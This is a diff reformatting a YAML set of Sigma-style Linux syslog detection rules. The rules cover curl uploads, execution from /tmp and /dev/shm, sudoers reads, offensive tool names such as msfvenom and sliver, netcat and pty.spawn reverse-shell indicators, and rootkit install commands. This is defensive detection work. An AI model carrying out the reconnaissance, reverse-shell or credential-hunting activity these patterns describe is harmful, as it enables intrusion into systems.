+  - /less
+  - /more
+  - /nl
+  - /tail
+  - /proc/2/
+  - /proc/
+  - /cgroup
+  - /sched
 ---
 id: SIGMA-00B90CC117
-name: "Suspicious Curl File Upload - Linux"
-description: "Detects a suspicious curl process start the adds a file to a web request"
+name: Suspicious Curl File Upload - Linux
+description: Detects a suspicious curl process start the adds a file to a web request
 severity: 8
-mitre: [T1567, T1105]
+mitre:
+- T1567
+- T1105
 match:
-  source: "syslog"
-  message|contains: ["/curl", "://localhost", "://127.0.0.1"]
+  source: syslog
+  message|contains:
+  - /curl
+  - ://localhost
+  - ://127.0.0.1
 ---
 id: SIGMA-B86D356D60
-name: "Suspicious Curl Change User Agents - Linux"
-description: "Detects a suspicious curl process start on linux with set useragent options"
+name: Suspicious Curl Change User Agents - Linux
+description: Detects a suspicious curl process start on linux with set useragent options
 severity: 8
-mitre: [T1071.001]
+mitre:
+- T1071.001
 match:
-  source: "syslog"
-  message|contains: ["/curl", "-a", "--user-agent"]
+  source: syslog
+  message|contains:
+  - /curl
+  - --user-agent
 ---
 id: SIGMA-11701DE9D5
-name: "Docker Container Discovery Via Dockerenv Listing"
-description: "Detects listing or file reading of \".dockerenv\" which can be a sing of potential container discovery"
+name: Docker Container Discovery Via Dockerenv Listing
+description: Detects listing or file reading of ".dockerenv" which can be a sing of
+  potential container discovery
 severity: 5
-mitre: [T1082]
+mitre:
+- T1082
 match:
-  source: "syslog"
-  message|contains: ["/cat", "/dir", "/find", "/ls", "/stat", "/test", "grep", ".dockerenv"]
+  source: syslog
+  message|contains:
+  - /cat
+  - /dir
+  - /find
+  - /ls
+  - /stat
+  - /test
+  - grep
+  - .dockerenv
 ---
 id: SIGMA-5CD16C8F44
-name: "Process Execution From Shared Memory Directory"
-description: "Detects the execution of a binary from the Linux shared memory directory /dev/shm. This directory is a tmpfs mount backed entirely by RAM and is abused by attackers for fileless malware staging because files written ther"
+name: Process Execution From Shared Memory Directory
+description: Detects the execution of a binary from the Linux shared memory directory
+  /dev/shm. This directory is a tmpfs mount backed entirely by RAM and is abused by
+  attackers for fileless malware staging because files written ther
 severity: 11
-mitre: [T1027.011]
+mitre:
+- T1027.011
 match:
-  source: "syslog"
-  message|contains: ["/dev/shm/"]
+  source: syslog
+  message|contains:
+  - /dev/shm/
 ---
 id: SIGMA-312B42B1BD
-name: "Potentially Suspicious Execution From Tmp Folder"
-description: "Detects a potentially suspicious execution of a process located in the '/tmp/' folder"
+name: Potentially Suspicious Execution From Tmp Folder
+description: Detects a potentially suspicious execution of a process located in the
+  '/tmp/' folder
 severity: 8
-mitre: [T1036]
+mitre:
+- T1036
 match:
-  source: "syslog"
-  message|contains: ["/tmp/", "/usr/bin/nextcloud"]
+  source: syslog
+  message|contains:
+  - /tmp/
+  - /usr/bin/nextcloud
 ---
 id: SIGMA-8344C0E557
-name: "Potential Discovery Activity Using Find - Linux"
-description: "Detects usage of \"find\" binary in a suspicious manner to perform discovery"
+name: Potential Discovery Activity Using Find - Linux
+description: Detects usage of "find" binary in a suspicious manner to perform discovery
 severity: 8
-mitre: [T1083]
+mitre:
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/find", "-perm -4000", "-perm -2000", "-perm 0777", "-perm -222", "-perm -o w", "-perm -o x", "-perm -u=s", "-perm -g=s"]
+  source: syslog
+  message|contains:
+  - /find
+  - -perm -4000
+  - -perm -2000
+  - -perm 0777
+  - -perm -222
+  - -perm -o w
+  - -perm -o x
+  - -perm -u=s
+  - -perm -g=s
 ---
 id: SIGMA-CFEC9D2964
-name: "Suspicious Git Clone - Linux"
-description: "Detects execution of \"git\" in order to clone a remote repository that contain suspicious keywords which might be suspicious"
+name: Suspicious Git Clone - Linux
+description: Detects execution of "git" in order to clone a remote repository that
+  contain suspicious keywords which might be suspicious
 severity: 8
-mitre: [T1593.003]
+mitre:
+- T1593.003
 match:
-  source: "syslog"
-  message|contains: ["/git", "clone", "exploit", "vulns", "vulnerability", "rce", "remotecodeexecution", "invoke-", "cve-", "poc-", "proofofconcept", "proxyshell"]
+  source: syslog
+  message|contains:
+  - /git
+  - clone
+  - exploit
+  - vulns
+  - vulnerability
+  - rce
+  - remotecodeexecution
+  - invoke-
+  - cve-
+  - poc-
+  - proofofconcept
+  - proxyshell
 ---
 id: SIGMA-1182F3B3E7
-name: "History File Deletion"
-description: "Detects events in which a history file gets deleted, e.g. the ~/bash_history to remove traces of malicious activity"
+name: History File Deletion
+description: Detects events in which a history file gets deleted, e.g. the ~/bash_history
+  to remove traces of malicious activity
 severity: 11
-mitre: [T1565.001]
+mitre:
+- T1565.001
 match:
-  source: "syslog"
-  message|contains: ["/rm", "/unlink", "/shred"]
+  source: syslog
+  message|contains:
+  - /rm
+  - /unlink
+  - /shred
 ---
 id: SIGMA-D7821FF145
-name: "Print History File Contents"
-description: "Detects events in which someone prints the contents of history files to the commandline or redirects it to a file for reconnaissance"
+name: Print History File Contents
+description: Detects events in which someone prints the contents of history files
+  to the commandline or redirects it to a file for reconnaissance
 severity: 8
-mitre: [T1592.004]
+mitre:
+- T1592.004
 match:
-  source: "syslog"
-  message|contains: ["/cat", "/head", "/tail", "/more"]
+  source: syslog
+  message|contains:
+  - /cat
+  - /head
+  - /tail
+  - /more
 ---
 id: SIGMA-A015E03214
-name: "Linux HackTool Execution"
-description: "Detects known hacktool execution based on image name."
+name: Linux HackTool Execution
+description: Detects known hacktool execution based on image name.
 severity: 11
-mitre: [T1587]
+mitre:
+- T1587
 match:
-  source: "syslog"
-  message|contains: ["/crackmapexec", "/havoc", "/merlin-agent", "/merlinserver-linux-x64", "/msfconsole", "/msfvenom", "/ps-empire server", "/ps-empire", "/sliver-client", "/sliver-server", "/villain.py", "/cobaltstrike"]
+  source: syslog
+  message|contains:
+  - /crackmapexec
+  - /havoc
+  - /merlin-agent
+  - /merlinserver-linux-x64
+  - /msfconsole
+  - /msfvenom
+  - /ps-empire server
+  - /ps-empire
+  - /sliver-client
+  - /sliver-server
+  - /villain.py
+  - /cobaltstrike
 ---
 id: SIGMA-43E26EB5CD
-name: "Potential Container Discovery Via Inodes Listing"
-description: "Detects listing of the inodes of the \"/\" directory to determine if the we are running inside of a container."
+name: Potential Container Discovery Via Inodes Listing
+description: Detects listing of the inodes of the "/" directory to determine if the
+  we are running inside of a container.
 severity: 5
-mitre: [T1082]
+mitre:
+- T1082
 match:
-  source: "syslog"
-  message|contains: ["/ls", "(?:\\s-[^-\\s]{0,20}i|\\s--inode\\s)", "(?:\\s-[^-\\s]{0,20}d|\\s--directory\\s)"]
+  source: syslog
+  message|contains:
+  - /ls
+  - (?:\s-[^-\s]{0,20}i|\s--inode\s)
+  - (?:\s-[^-\s]{0,20}d|\s--directory\s)
 ---
 id: SIGMA-EA3ECAD2DB
-name: "Interactive Bash Suspicious Children"
-description: "Detects suspicious interactive bash as a parent to rather uncommon child processes"
+name: Interactive Bash Suspicious Children
+description: Detects suspicious interactive bash as a parent to rather uncommon child
+  processes
 severity: 8
-mitre: [T1059.004, T1036]
+mitre:
+- T1059.004
+- T1036
 match:
-  source: "syslog"
-  message|contains: ["bash -i", "-c import", "base64", "pty.spawn", "whoami", "iptables", "/ncat", "/nc", "/netcat"]
+  source: syslog
+  message|contains:
+  - bash -i
+  - -c import
+  - base64
+  - pty.spawn
+  - whoami
+  - iptables
+  - /ncat
+  - /nc
+  - /netcat
 ---
 id: SIGMA-D292E0AF9A
-name: "Suspicious Java Children Processes"
-description: "Detects java process spawning suspicious children"
+name: Suspicious Java Children Processes
+description: Detects java process spawning suspicious children
 severity: 11
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["/java", "/bin/sh", "bash", "dash", "ksh", "zsh", "csh", "fish", "curl", "wget", "python"]
+  source: syslog
+  message|contains:
+  - /java
+  - /bin/sh
+  - bash
+  - dash
+  - ksh
+  - zsh
+  - csh
+  - fish
+  - curl
+  - wget
+  - python
 ---
 id: SIGMA-3E102CD9A7
-name: "Linux Network Service Scanning Tools Execution"
-description: "Detects execution of network scanning and reconnaissance tools. These tools can be used for the enumeration of local or remote network services for example."
+name: Linux Network Service Scanning Tools Execution
+description: Detects execution of network scanning and reconnaissance tools. These
+  tools can be used for the enumeration of local or remote network services for example.
 severity: 5
-mitre: [T1046]
+mitre:
+- T1046
 match:
-  source: "syslog"
-  message|contains: ["/nc", "/ncat", "/netcat", "/socat", "/autorecon", "/hping", "/hping2", "/hping3", "/naabu", "/nmap", "/nping", "/telnet"]
+  source: syslog
+  message|contains:
+  - /nc
+  - /ncat
+  - /netcat
+  - /socat
+  - /autorecon
+  - /hping
+  - /hping2
+  - /hping3
+  - /naabu
+  - /nmap
+  - /nping
+  - /telnet
 ---
 id: SIGMA-880973F397
-name: "Linux Shell Pipe to Shell"
-description: "Detects suspicious process command line that starts with a shell that executes something and finally gets piped into another shell"
+name: Linux Shell Pipe to Shell
+description: Detects suspicious process command line that starts with a shell that
+  executes something and finally gets piped into another shell
 severity: 8
-mitre: [T1140]
+mitre:
+- T1140
 match:
-  source: "syslog"
-  message|contains: ["/bin/bash -c", "/bin/sh -c", "bash -c", "sh -c"]
+  source: syslog
+  message|contains:
+  - /bin/bash -c
+  - /bin/sh -c
+  - bash -c
+  - sh -c
 ---
 id: SIGMA-0F79C4D24E
-name: "Access of Sudoers File Content"
-description: "Detects the execution of a text-based file access or inspection utilities to read the content of /etc/sudoers in order to potentially list all users that have sudo rights."
+name: Access of Sudoers File Content
+description: Detects the execution of a text-based file access or inspection utilities
+  to read the content of /etc/sudoers in order to potentially list all users that
+  have sudo rights.
 severity: 8
-mitre: [T1592.004]
+mitre:
+- T1592.004
 match:
-  source: "syslog"
-  message|contains: ["/cat", "/ed", "/egrep", "/emacs", "/fgrep", "/grep", "/head", "/less", "/more", "/nano", "/tail", "/etc/sudoers"]
+  source: syslog
+  message|contains:
+  - /cat
+  - /ed
+  - /egrep
+  - /emacs
+  - /fgrep
+  - /grep
+  - /head
+  - /less
+  - /more
+  - /nano
+  - /tail
+  - /etc/sudoers
 ---
 id: SIGMA-0CF7A15788
-name: "Linux Recon Indicators"
-description: "Detects events with patterns found in commands used for reconnaissance on linux systems"
+name: Linux Recon Indicators
+description: Detects events with patterns found in commands used for reconnaissance
+  on linux systems
 severity: 11
-mitre: [T1592.004, T1552.001]
+mitre:
+- T1592.004
+- T1552.001
 match:
-  source: "syslog"
-  message|contains: ["-name .htpasswd", "-perm -4000"]
+  source: syslog
+  message|contains:
+  - -name .htpasswd
+  - -perm -4000
 ---
 id: SIGMA-F0025A69E1
-name: "Script Interpreter Spawning Credential Scanner - Linux"
-description: "Detects a script interpreter process (like node.js or bun) spawning a known credential scanning tool (e.g., trufflehog, gitleaks). This behavior is indicative of an attempt to find and steal secrets, as seen in the \"Shai"
+name: Script Interpreter Spawning Credential Scanner - Linux
+description: Detects a script interpreter process (like node.js or bun) spawning a
+  known credential scanning tool (e.g., trufflehog, gitleaks). This behavior is indicative
+  of an attempt to find and steal secrets, as seen in the "Shai
 severity: 11
-mitre: [T1552, T1005, T1059.004]
+mitre:
+- T1552
+- T1005
+- T1059.004
 match:
-  source: "syslog"
-  message|contains: ["/node", "/bun"]
+  source: syslog
+  message|contains:
+  - /node
+  - /bun
 ---
 id: SIGMA-86157017C2
-name: "Potential Suspicious Change To Sensitive/Critical Files"
-description: "Detects changes of sensitive and critical files. Monitors files that you don't expect to change without planning on Linux system. These files include, but are not limited to, system configuration files, authentication fi"
+name: Potential Suspicious Change To Sensitive/Critical Files
+description: Detects changes of sensitive and critical files. Monitors files that
+  you don't expect to change without planning on Linux system. These files include,
+  but are not limited to, system configuration files, authentication fi
 severity: 8
-mitre: [T1565.001]
+mitre:
+- T1565.001
 match:
-  source: "syslog"
-  message|contains: ["/cat", "/echo", "/grep", "/head", "/more", "/tail", ">", "/emacs", "/nano", "/sed", "/vi", "/vim"]
+  source: syslog
+  message|contains:
+  - /cat
+  - /echo
+  - /grep
+  - /head
+  - /more
+  - /tail
+  - /emacs
+  - /nano
+  - /sed
+  - /vi
+  - /vim
 ---
 id: SIGMA-2FADE0B674
-name: "Shell Execution Of Process Located In Tmp Directory"
-description: "Detects execution of shells from a parent process located in a temporary (/tmp) directory"
+name: Shell Execution Of Process Located In Tmp Directory
+description: Detects execution of shells from a parent process located in a temporary
+  (/tmp) directory
 severity: 11
 match:
-  source: "syslog"
-  message|contains: ["/tmp/", "/bash", "/csh", "/dash", "/fish", "/ksh", "/sh", "/zsh"]
+  source: syslog
+  message|contains:
+  - /tmp/
+  - /bash
+  - /csh
+  - /dash
+  - /fish
+  - /ksh
+  - /sh
+  - /zsh
 ---
 id: SIGMA-30BCCE2651
-name: "Execution Of Script Located In Potentially Suspicious Directory"
-description: "Detects executions of scripts located in potentially suspicious locations such as \"/tmp\" via a shell such as \"bash\", \"sh\", etc."
+name: Execution Of Script Located In Potentially Suspicious Directory
+description: Detects executions of scripts located in potentially suspicious locations
+  such as "/tmp" via a shell such as "bash", "sh", etc.
 severity: 8
 match:
-  source: "syslog"
-  message|contains: ["/bash", "/csh", "/dash", "/fish", "/ksh", "/sh", "/zsh", "-c", "/tmp/"]
+  source: syslog
+  message|contains:
+  - /bash
+  - /csh
+  - /dash
+  - /fish
+  - /ksh
+  - /sh
+  - /zsh
+  - /tmp/
 ---
 id: SIGMA-818F7B240F
-name: "Suspicious Web Server Child Process - Linux"
-description: "Detects suspicious child processes spawned by web server processes. This may indicate webshell activity or successful remote code execution (RCE) via exploitation of a public-facing application."
+name: Suspicious Web Server Child Process - Linux
+description: Detects suspicious child processes spawned by web server processes. This
+  may indicate webshell activity or successful remote code execution (RCE) via exploitation
+  of a public-facing application.
 severity: 11
-mitre: [T1190, T1505.003]
+mitre:
+- T1190
+- T1505.003
 match:
-  source: "syslog"
-  message|contains: ["/apache", "/apache2", "/caddy", "/frankenphp", "/gunicorn", "/httpd", "/lighttpd", "/nginx", "/node", "/nodejs", "/passenger", "/php"]
+  source: syslog
+  message|contains:
+  - /apache
+  - /apache2
+  - /caddy
+  - /frankenphp
+  - /gunicorn
+  - /httpd
+  - /lighttpd
+  - /nginx
+  - /node
+  - /nodejs
+  - /passenger
+  - /php
 ---
 id: SIGMA-42DF45E7E6
-name: "System Information Discovery"
-description: "Detects system information discovery commands"
+name: System Information Discovery
+description: Detects system information discovery commands
 severity: 4
-mitre: [T1082]
+mitre:
+- T1082
 match:
-  source: "syslog"
-  message|contains: ["/uname", "/hostname", "/uptime", "/lspci", "/dmidecode", "/lscpu", "/lsmod"]
+  source: syslog
+  message|contains:
+  - /uname
+  - /hostname
+  - /uptime
+  - /lspci
+  - /dmidecode
+  - /lscpu
+  - /lsmod
 ---
 id: SIGMA-4C519226F0
-name: "System Network Connections Discovery - Linux"
-description: "Detects attempts to discover system network connections via common Linux utilities. Adversaries may use tools such as netstat, ss, or lsof to enumerate active connections, open ports, and listening services on a compromi"
+name: System Network Connections Discovery - Linux
+description: Detects attempts to discover system network connections via common Linux
+  utilities. Adversaries may use tools such as netstat, ss, or lsof to enumerate active
+  connections, open ports, and listening services on a compromi
 severity: 5
-mitre: [T1049]
+mitre:
+- T1049
 match:
-  source: "syslog"
-  message|contains: ["/lsof", "/netstat", "/sockstat", "/ss"]
+  source: syslog
+  message|contains:
+  - /lsof
+  - /netstat
+  - /sockstat
+  - /ss
 ---
 id: SIGMA-E7BD1CFAB4
-name: "System Network Discovery - Linux"
-description: "Detects enumeration of local network configuration"
+name: System Network Discovery - Linux
+description: Detects enumeration of local network configuration
 severity: 4
-mitre: [T1016]
+mitre:
+- T1016
 match:
-  source: "syslog"
-  message|contains: ["/firewall-cmd", "/ufw", "/iptables", "/netstat", "/ss", "/ip", "/ifconfig", "/systemd-resolve", "/route", "/etc/resolv.conf"]
+  source: syslog
+  message|contains:
+  - /firewall-cmd
+  - /ufw
+  - /iptables
+  - /netstat
+  - /ss
+  - /ip
+  - /ifconfig
+  - /systemd-resolve
+  - /route
+  - /etc/resolv.conf
 ---
 id: SIGMA-C172B7B5F3
-name: "Mask System Power Settings Via Systemctl"
-description: "Detects the use of systemctl mask to disable system power management targets such as suspend, hibernate, or hybrid sleep. Adversaries may mask these targets to prevent a system from entering sleep or shutdown states, ens"
+name: Mask System Power Settings Via Systemctl
+description: Detects the use of systemctl mask to disable system power management
+  targets such as suspend, hibernate, or hybrid sleep. Adversaries may mask these
+  targets to prevent a system from entering sleep or shutdown states, ens
 severity: 11
-mitre: [T1653]
+mitre:
+- T1653
 match:
-  source: "syslog"
-  message|contains: ["/systemctl", "mask", "suspend.target", "hibernate.target", "hybrid-sleep.target"]
+  source: syslog
+  message|contains:
+  - /systemctl
+  - mask
+  - suspend.target
+  - hibernate.target
+  - hybrid-sleep.target
 ---
 id: SIGMA-3154510534
-name: "Touch Suspicious Service File"
-description: "Detects usage of the \"touch\" process in service file."
+name: Touch Suspicious Service File
+description: Detects usage of the "touch" process in service file.
 severity: 8
-mitre: [T1070.006]
+mitre:
+- T1070.006
 match:
-  source: "syslog"
-  message|contains: ["/touch", "-t", ".service"]
+  source: syslog
+  message|contains:
+  - /touch
+  - .service
 ---
 id: SIGMA-0326C3C878
-name: "Triple Cross eBPF Rootkit Execve Hijack"
-description: "Detects execution of a the file \"execve_hijack\" which is used by the Triple Cross rootkit as a way to elevate privileges"
+name: Triple Cross eBPF Rootkit Execve Hijack
+description: Detects execution of a the file "execve_hijack" which is used by the
+  Triple Cross rootkit as a way to elevate privileges
 severity: 11
 match:
-  source: "syslog"
-  message|contains: ["/sudo", "execve_hijack"]
+  source: syslog
+  message|contains:
+  - /sudo
+  - execve_hijack
 ---
 id: SIGMA-22236D75D5
-name: "Triple Cross eBPF Rootkit Install Commands"
-description: "Detects default install commands of the Triple Cross eBPF rootkit based on the \"deployer.sh\" script"
+name: Triple Cross eBPF Rootkit Install Commands
+description: Detects default install commands of the Triple Cross eBPF rootkit based
+  on the "deployer.sh" script
 severity: 11
-mitre: [T1014]
+mitre:
+- T1014
 match:
-  source: "syslog"
-  message|contains: ["/sudo", "tc", "enp0s3", "qdisc", "filter"]
+  source: syslog
+  message|contains:
+  - /sudo
+  - enp0s3
+  - qdisc
+  - filter
 ---
 id: SIGMA-08F260696F
-name: "User Has Been Deleted Via Userdel"
-description: "Detects execution of the \"userdel\" binary. Which is used to delete a user account and related files. This is sometimes abused by threat actors in order to cover their tracks"
+name: User Has Been Deleted Via Userdel
+description: Detects execution of the "userdel" binary. Which is used to delete a
+  user account and related files. This is sometimes abused by threat actors in order
+  to cover their tracks
 severity: 8
-mitre: [T1531]
+mitre:
+- T1531
 match:
-  source: "syslog"
-  message|contains: ["/userdel"]
+  source: syslog
+  message|contains:
+  - /userdel
 ---
 id: SIGMA-6A50F16C3B
-name: "User Added To Root/Sudoers Group Using Usermod"
-description: "Detects usage of the \"usermod\" binary to add users add users to the root or suoders groups"
+name: User Added To Root/Sudoers Group Using Usermod
+description: Detects usage of the "usermod" binary to add users add users to the root
+  or suoders groups
 severity: 8
 match:
-  source: "syslog"
-  message|contains: ["/usermod", "-ag root", "-ag sudoers"]
+  source: syslog
+  message|contains:
+  - /usermod
+  - -ag root
+  - -ag sudoers
 ---
 id: SIGMA-7AB8F73AFC
-name: "Vim GTFOBin Abuse - Linux"
-description: "Detects the use of \"vim\" and it's siblings commands to execute a shell or proxy commands. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environ"
+name: Vim GTFOBin Abuse - Linux
+description: Detects the use of "vim" and it's siblings commands to execute a shell
+  or proxy commands. Such behavior may be associated with privilege escalation, unauthorized
+  command execution, or to break out from restricted environ
 severity: 11
-mitre: [T1059, T1083]
+mitre:
+- T1059
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/rvim", "/vi", "/vim", "/vimdiff", "--cmd", "-c", ":!/", ":!$", ":!..", ":lua", ":py", ":shell"]
+  source: syslog
+  message|contains:
+  - /rvim
+  - /vi
+  - /vim
+  - /vimdiff
+  - --cmd
+  - :!/
+  - :!$
+  - :!..
+  - :lua
+  - :py
+  - :shell
 ---
 id: SIGMA-CF610C15ED
-name: "Download File To Potentially Suspicious Directory Via Wget"
-description: "Detects the use of wget to download content to a suspicious directory"
+name: Download File To Potentially Suspicious Directory Via Wget
+description: Detects the use of wget to download content to a suspicious directory
 severity: 8
-mitre: [T1105]
+mitre:
+- T1105
 match:
-  source: "syslog"
-  message|contains: ["/wget", "/tmp/"]
+  source: syslog
+  message|contains:
+  - /wget
+  - /tmp/
 ---
 id: SIGMA-4E25AF4B24
-name: "Potential Xterm Reverse Shell"
-description: "Detects usage of \"xterm\" as a potential reverse shell tunnel"
+name: Potential Xterm Reverse Shell
+description: Detects usage of "xterm" as a potential reverse shell tunnel
 severity: 8
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["xterm", "-display", ":1"]
+  source: syslog
+  message|contains:
+  - xterm
+  - -display
